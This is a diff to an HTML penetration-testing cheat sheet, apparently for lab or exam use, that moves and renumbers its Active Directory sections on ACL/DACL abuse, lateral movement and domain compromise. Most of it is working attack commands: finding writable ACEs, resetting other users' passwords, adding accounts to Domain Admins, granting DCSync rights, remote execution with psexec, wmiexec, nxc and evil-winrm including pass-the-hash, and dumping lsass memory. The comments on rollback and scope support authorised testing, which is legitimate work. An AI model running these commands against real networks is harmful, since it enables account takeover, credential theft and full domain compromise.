@@ -1037,8 +1037,103 @@ WHAT privilege does that change produce?
 CAN IT BE CHAINED TO ANOTHER OBJECT?
 </code></pre>
 </details>
+<details id="ref-9-10-acl-dacl-abuse">
+<summary>🔐 9.9 ACL / DACL Abuse</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Use this when you have GenericAll, WriteDacl, WriteOwner, or similar rights on an AD object.</p><p><b>Needs:</b> the exact right and target object confirmed, plus a rollback note.</p><p><b>Expected output:</b> Look for the changed ACL taking effect, then the logon or reset it enables.</p><p><b>If it fails:</b> If it fails, check inheritance and whether you modified the right object instance.</p></div>
+<p><code>[AD:ACL]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FIND EXPLOITABLE ACES ──
+# PowerView:
+Find-InterestingDomainAcl -ResolveGUIDs | Where-Object {$_.IdentityReferenceName -eq "lowprivuser"}
+# All writable ACEs for current user:
+Get-ObjectAcl -SamAccountName * -ResolveGUIDs | Where-Object {$_.ActiveDirectoryRights -match "GenericAll|GenericWrite|WriteDacl|WriteOwner|WriteProperty" -and $_.IdentityReferenceName -match "lowprivuser"}
+
+# BloodHound shows these too (red edges)
+
+# ── GENERICALL ON USER ──
+# Change password:
+net user target '<generated-password>' /domain  # placeholder — generate it, record it, never paste a guessable password
+# PowerShell:
+$pass = ConvertTo-SecureString "<generated-password>" -AsPlainText -Force
+Set-ADAccountPassword -Identity target -NewPassword $pass -Reset -Confirm:$false
+# Force password reset on next login:
+Set-ADUser target -ChangePasswordAtLogon $true
+
+# ── GENERICALL / GENERICWRITE ON GROUP ──
+# Add member:
+net group "Domain Admins" lowprivuser /add /domain  # only if the edge plan verifies it; remove after: net group "Domain Admins" lowprivuser /delete /domain
+Add-ADGroupMember -Identity "Domain Admins" -Members lowprivuser
+
+# ── WRITEDACL ──
+# Grant DCSync to self — ONLY after the 9.6D edge-desk gate (read the DACL
+# and back it up first; see 9.6A). The PowerView "-Rights DCSync" form is
+# UNVERIFIED and is not given here. Verified alternative (confirm with
+# installed impacket-dacledit -h first):
+impacket-dacledit -action write -rights DCSync -target "DC=domain,DC=com" -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"
+# That grants the DS-Replication-Get-Changes / Get-Changes-All ACEs.
+# Then DCSync — one account first (see 9.11).
+
+# ── WRITEOWNER ──
+# Take ownership, then modify:
+Set-DomainObjectOwner -Identity target -OwnerIdentity attacker
+Add-ObjectACL -TargetIdentity target -PrincipalIdentity attacker -Rights All
+
+# ── FORCECHANGEPASSWORD ──
+$pass = ConvertTo-SecureString "<generated-password>" -AsPlainText -Force
+Set-DomainUserPassword -Identity target -AccountPassword $pass
+
+# ── ADDMEMBER ──
+Add-ADGroupMember -Identity "Domain Admins" -Members attacker
+net group "Domain Admins" attacker /add /domain  # only if the edge plan verifies it; remove after: net group "Domain Admins" attacker /delete /domain
+</code></pre>
+</details>
+<details id="ref-9-11-lateral-movement-in-ad">
+<summary>🏃 9.10 Lateral Movement in AD</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Use this when a credential or hash is proven on one host and you need the next host.</p><p><b>Needs:</b> valid material, reachable service (SMB, WinRM, RDP, LDAP), and local admin proof.</p><p><b>Expected output:</b> Look for a shell or session on the next host with identity confirmed by whoami.</p><p><b>If it fails:</b> If it fails, distinguish auth success from admin rights; Pwn3d! matters, not just logon.</p></div>
+<p><code>[AD:LATERAL]</code></p>
+<pre class="ref-code"><code class="language-bash"># $TARGET = one justified host per line (IP/FQDN) — $IP was undefined in this
+# file, so every line below uses $TARGET. Define it before running a line:
+#   export TARGET='<target-host>'
+# ── REMOTE CODE EXECUTION (choose based on what's open) ──
+# WinRM (5985): evil-winrm
+# SMB (445): psexec, smbexec, atexec
+# WMI (135): wmiexec
+# DCOM (135): dcomexec
+# SSH (22): ssh
+# RDP (3389): xfreerdp
+
+# ── IMPACKET SUITE ──
+impacket-psexec $DOMAIN/user@$TARGET               # Creates service, uploads binary
+impacket-psexec $DOMAIN/user@$TARGET -hashes :NTLMHASH
+impacket-wmiexec $DOMAIN/user@$TARGET              # WMI — no service created
+impacket-smbexec $DOMAIN/user@$TARGET              # SMB — no binary on disk
+impacket-atexec $DOMAIN/user@$TARGET "whoami"      # Task scheduler
+impacket-dcomexec $DOMAIN/$AUTH_USER@$TARGET_HOST 'cmd.exe /c whoami' -object MMC20  # DCOM
+
+# ── nxc ──
+nxc smb $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'           # cmd
+nxc smb $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -X 'Get-Process'      # PowerShell
+nxc winrm $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'
+nxc smb $TARGET -u admin -H HASH  # Validate one justified host first; use Credential Debt for any expansion
+
+# ── EVIL-WINRM ──
+evil-winrm -i $TARGET -u "$AUTH_USER" -p "$AUTH_PASS"
+# Upload tool:
+upload /tmp/winPEAS.exe
+# Capture the flag in place from this interactive target shell:
+ipconfig
+copy C:\Users\Administrator\Desktop\proof.txt C:\Users\Public\proof.txt
+type C:\Users\Public\proof.txt  # evidence in a known path, not wherever the shell started
+
+# ── ENABLE WINRM (from local admin) ──
+# Check first whether WinRM was already enabled; only then enable it:
+#   winrm enumerate winrm/config/listener
+Enable-PSRemoting -Force  # rollback when done: Disable-PSRemoting -Force
+winrm quickconfig -quiet
+netsh advfirewall firewall add rule name="WinRM" dir=in action=allow protocol=TCP localport=5985
+</code></pre>
+</details>
 <details id="ref-9-9-domain-compromise-final-steps">
-<summary>💀 9.9 Domain Compromise --- Final Steps</summary>
+<summary>💀 9.11 Domain Compromise --- Final Steps</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when you have Domain Admin equivalent rights and need proof plus persistence-free closure.</p><p><b>If it fails:</b> If it fails, your rights are partial; go back to the graph for the missing edge.</p></div>
 <pre class="ref-code"><code class="language-bash"># ── DCSYNC (one account first) ──
 # Requires: DCSync rights (DA, or granted via ACL)
@@ -1102,104 +1197,9 @@ rundll32.exe C:\windows\System32\comsvcs.dll MiniDump (Get-Process lsass).Id C:\
 pypykatz lsa minidump lsass.dmp
 </code></pre>
 </details>
-<details id="ref-9-10-acl-dacl-abuse">
-<summary>🔐 9.10 ACL / DACL Abuse</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when you have GenericAll, WriteDacl, WriteOwner, or similar rights on an AD object.</p><p><b>Needs:</b> the exact right and target object confirmed, plus a rollback note.</p><p><b>Expected output:</b> Look for the changed ACL taking effect, then the logon or reset it enables.</p><p><b>If it fails:</b> If it fails, check inheritance and whether you modified the right object instance.</p></div>
-<p><code>[AD:ACL]</code></p>
-<pre class="ref-code"><code class="language-bash"># ── FIND EXPLOITABLE ACES ──
-# PowerView:
-Find-InterestingDomainAcl -ResolveGUIDs | Where-Object {$_.IdentityReferenceName -eq "lowprivuser"}
-# All writable ACEs for current user:
-Get-ObjectAcl -SamAccountName * -ResolveGUIDs | Where-Object {$_.ActiveDirectoryRights -match "GenericAll|GenericWrite|WriteDacl|WriteOwner|WriteProperty" -and $_.IdentityReferenceName -match "lowprivuser"}
-
-# BloodHound shows these too (red edges)
-
-# ── GENERICALL ON USER ──
-# Change password:
-net user target '<generated-password>' /domain  # placeholder — generate it, record it, never paste a guessable password
-# PowerShell:
-$pass = ConvertTo-SecureString "<generated-password>" -AsPlainText -Force
-Set-ADAccountPassword -Identity target -NewPassword $pass -Reset -Confirm:$false
-# Force password reset on next login:
-Set-ADUser target -ChangePasswordAtLogon $true
-
-# ── GENERICALL / GENERICWRITE ON GROUP ──
-# Add member:
-net group "Domain Admins" lowprivuser /add /domain  # only if the edge plan verifies it; remove after: net group "Domain Admins" lowprivuser /delete /domain
-Add-ADGroupMember -Identity "Domain Admins" -Members lowprivuser
-
-# ── WRITEDACL ──
-# Grant DCSync to self — ONLY after the 9.6D edge-desk gate (read the DACL
-# and back it up first; see 9.6A). The PowerView "-Rights DCSync" form is
-# UNVERIFIED and is not given here. Verified alternative (confirm with
-# installed impacket-dacledit -h first):
-impacket-dacledit -action write -rights DCSync -target "DC=domain,DC=com" -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"
-# That grants the DS-Replication-Get-Changes / Get-Changes-All ACEs.
-# Then DCSync — one account first (see 9.9).
-
-# ── WRITEOWNER ──
-# Take ownership, then modify:
-Set-DomainObjectOwner -Identity target -OwnerIdentity attacker
-Add-ObjectACL -TargetIdentity target -PrincipalIdentity attacker -Rights All
-
-# ── FORCECHANGEPASSWORD ──
-$pass = ConvertTo-SecureString "<generated-password>" -AsPlainText -Force
-Set-DomainUserPassword -Identity target -AccountPassword $pass
-
-# ── ADDMEMBER ──
-Add-ADGroupMember -Identity "Domain Admins" -Members attacker
-net group "Domain Admins" attacker /add /domain  # only if the edge plan verifies it; remove after: net group "Domain Admins" attacker /delete /domain
-</code></pre>
-</details>
-<details id="ref-9-11-lateral-movement-in-ad">
-<summary>🏃 9.11 Lateral Movement in AD</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when a credential or hash is proven on one host and you need the next host.</p><p><b>Needs:</b> valid material, reachable service (SMB, WinRM, RDP, LDAP), and local admin proof.</p><p><b>Expected output:</b> Look for a shell or session on the next host with identity confirmed by whoami.</p><p><b>If it fails:</b> If it fails, distinguish auth success from admin rights; Pwn3d! matters, not just logon.</p></div>
-<p><code>[AD:LATERAL]</code></p>
-<pre class="ref-code"><code class="language-bash"># $TARGET = one justified host per line (IP/FQDN) — $IP was undefined in this
-# file, so every line below uses $TARGET. Define it before running a line:
-#   export TARGET='<target-host>'
-# ── REMOTE CODE EXECUTION (choose based on what's open) ──
-# WinRM (5985): evil-winrm
-# SMB (445): psexec, smbexec, atexec
-# WMI (135): wmiexec
-# DCOM (135): dcomexec
-# SSH (22): ssh
-# RDP (3389): xfreerdp
-
-# ── IMPACKET SUITE ──
-impacket-psexec $DOMAIN/user@$TARGET               # Creates service, uploads binary
-impacket-psexec $DOMAIN/user@$TARGET -hashes :NTLMHASH
-impacket-wmiexec $DOMAIN/user@$TARGET              # WMI — no service created
-impacket-smbexec $DOMAIN/user@$TARGET              # SMB — no binary on disk
-impacket-atexec $DOMAIN/user@$TARGET "whoami"      # Task scheduler
-impacket-dcomexec $DOMAIN/$AUTH_USER@$TARGET_HOST 'cmd.exe /c whoami' -object MMC20  # DCOM
-
-# ── nxc ──
-nxc smb $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'           # cmd
-nxc smb $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -X 'Get-Process'      # PowerShell
-nxc winrm $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'
-nxc smb $TARGET -u admin -H HASH  # Validate one justified host first; use Credential Debt for any expansion
-
-# ── EVIL-WINRM ──
-evil-winrm -i $TARGET -u "$AUTH_USER" -p "$AUTH_PASS"
-# Upload tool:
-upload /tmp/winPEAS.exe
-# Capture the flag in place from this interactive target shell:
-ipconfig
-copy C:\Users\Administrator\Desktop\proof.txt C:\Users\Public\proof.txt
-type C:\Users\Public\proof.txt  # evidence in a known path, not wherever the shell started
-
-# ── ENABLE WINRM (from local admin) ──
-# Check first whether WinRM was already enabled; only then enable it:
-#   winrm enumerate winrm/config/listener
-Enable-PSRemoting -Force  # rollback when done: Disable-PSRemoting -Force
-winrm quickconfig -quiet
-netsh advfirewall firewall add rule name="WinRM" dir=in action=allow protocol=TCP localport=5985
-</code></pre>
-</details>
 <hr/>
 <details id="ref-9-x-standalone-fast-path-foothold-root-without-wandering">
-<summary>🎯 9.x STANDALONE FAST PATH — Foothold → Root Without Wandering</summary>
+<summary>🎯 9.12 STANDALONE FAST PATH — Foothold → Root Without Wandering</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this on standalone machines to go foothold to root without wandering.</p><p><b>If it fails:</b> If it fails, park with a written return condition and rotate to the next machine.</p></div>
 <p><code>[AD:FLOW]</code></p>
 <h3>Foothold triage</h3>
